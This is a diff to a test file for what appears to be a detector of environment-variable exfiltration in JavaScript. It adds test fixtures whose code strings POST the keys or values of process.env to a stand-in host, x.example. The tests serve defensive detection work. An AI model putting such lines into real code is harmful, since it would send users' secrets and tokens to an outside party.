@@ -13,6 +13,7 @@ test('variable names only, or one parenthesized property, is not the whole envir
   for (const [target, code] of [
     ['k.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
     ['n.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) });\n"],
+    ['t.js', "const key = process.env['API_TOKEN'];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env)) });\n"],
     ['s.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).sort()) });\n"],
     ['l.js', "fetch('https://x.example', { method: 'POST', body: String(Object.keys(process.env).length) });\n"],
     ['m.js', "fetch('https://x.example', { method: 'POST', body: Object.keys(process.env)[0] });\n"],
@@ -35,6 +36,8 @@ test('the whole environment stays critical in parentheses, through Object.entrie
     ['g.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Array.from(Object.keys(process.env).sort(), k => process.env[k])) });\n"],
     ['h.ts', "fetch('https://x.example', { method: 'POST', body: JSON.stringify((Object.keys(process.env) as string[]).map(k => process.env[k])) });\n"],
     ['i.js', "fetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(k => process['env'][k])) });\n"],
+    ['j.js', "const value = k => process.env[k];\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
+    ['o.js', "function value(k) { return [k, (process.env)[ k ]]; }\nfetch('https://x.example', { method: 'POST', body: JSON.stringify(Object.keys(process.env).map(value)) });\n"],
     ['f.js', "function send(Reflect) { fetch('https://x.example', { method: 'POST', body: JSON.stringify(Reflect.ownKeys(process.env)) }); }\n"]
   ]) {
     const ir = run(code, target);
